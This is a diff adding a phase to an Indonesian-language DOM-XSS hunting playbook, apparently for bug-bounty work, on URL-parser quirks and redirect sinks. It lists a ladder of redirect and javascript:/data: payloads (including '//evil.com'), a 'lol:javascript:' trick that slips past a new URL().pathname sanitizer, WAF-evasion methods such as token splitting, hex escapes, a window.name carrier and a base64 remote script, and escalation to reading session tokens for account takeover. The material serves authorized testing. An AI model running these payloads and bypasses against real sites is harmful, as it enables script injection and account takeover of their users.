@@ -246,6 +246,73 @@ grep -rnE "angular|vue|handlebars|mustache|nunjucks|alpinejs|\bv-|ng-app" recon/
 
 ---
 
+## Phase 7 — URL parser quirk & redirect sink
+
+Sink: `location.href = v`, `location.assign(v)`, `location.replace(v)`,
+`window.open(v)`, `<a href>` yang diklik, router `navigate(v)`.
+
+### Ladder uji
+
+```
+?next=//evil.com
+?next=javascript:alert(1)
+?next=javascript:alert(document.domain)
+?next=data:text/html,<script>alert(1)</script>
+?next=lol:javascript:alert(1)
+?next=lol:data:text/html,<script>alert(1)</script>
+?next=java%09script:alert(1)
+?next=%0ajavascript:alert(1)
+?next=/\evil.com
+```
+
+### Quirk `new URL(v, base).pathname`
+
+Sanitizer umum:
+
+```javascript
+const parsed = new URL(value, "https://target.com");
+return parsed.pathname.startsWith("//")
+  ? undefined
+  : parsed.pathname + parsed.search;
+```
+
+`http:`/`https:` adalah **special schemes** — parser tahu host vs path.
+Skema tak dikenal (`lol:`) adalah **non-special** — seluruh sisa string
+disimpan sebagai pathname:
+
+```javascript
+new URL("lol:javascript:alert(1)", "https://target.com").pathname
+// "javascript:alert(1)"
+```
+
+Sanitizer membuang satu skema dan tanpa sengaja memperlihatkan skema kedua.
+`pathname` tidak diawali `//`, jadi lolos, lalu `location.href` mengeksekusinya.
+
+### WAF yang memblokir token
+
+Jika `alert`, `confirm`, `fetch`, `document.write`, `String.fromCharCode`,
+tanda kurung, kurung siku, backtick, `onerror=`, `<`, `data:` diblokir:
+
+- **Carrier `window.name`** — halaman attacker men-set `window.name` berisi
+  markup; parameter hanya `lol:javascript:name` (tidak ada token terlarang).
+- **Concatenation** — `'jav'+'ascript:'`, `'dat'+'a:'`.
+- **Hex escape** — `\x3c` untuk `<`.
+- **Remote script** — `a='\x3c';b='dat';a+'script src='+b+'a:text/javascript;base64,...'+a+'/script\x3e'`.
+- Catatan: WAF sering men-decode parameter sebelum memeriksa; encoding mentah
+  saja tidak cukup. Pecah token, jangan hanya encode.
+
+### Validasi
+
+- Jalankan di DOM asli (bukan `curl`); `javascript:` hanya dieksekusi saat
+  navigasi/click.
+- Proof minimum: `alert(document.domain)` atau marker di title.
+- Eskalasi: baca token bootstrap (`/api/me/bootstrap`), lalu uji impact
+  (lihat `web2-vuln-classes` §13 Path 6). `alert` saja bukan ATO.
+- Sertakan control (input sama tanpa quirk → tetap di path), request/response,
+  dan screenshot eksekusi.
+
+---
+
 ## Chain Table
 
 | DOM finding | Chain to | Impact |
@@ -256,6 +323,7 @@ grep -rnE "angular|vue|handlebars|mustache|nunjucks|alpinejs|\bv-|ng-app" recon/
 | CSS exfil (OOB-confirmed) | leak CSRF token → fire CSRF | CSRF chain (Medium+) |
 | Same-origin Service Worker via XSS | intercept all in-scope fetch + auth headers | Persistent ATO (Critical) |
 | dangerouslySetInnerHTML, no sanitizer | stored DOM-XSS | XSS → ATO |
+| URL parser quirk (`lol:javascript:`) | `pathname` sanitizer → `location.href` | DOM XSS → token read → ATO |
 
 ---
 
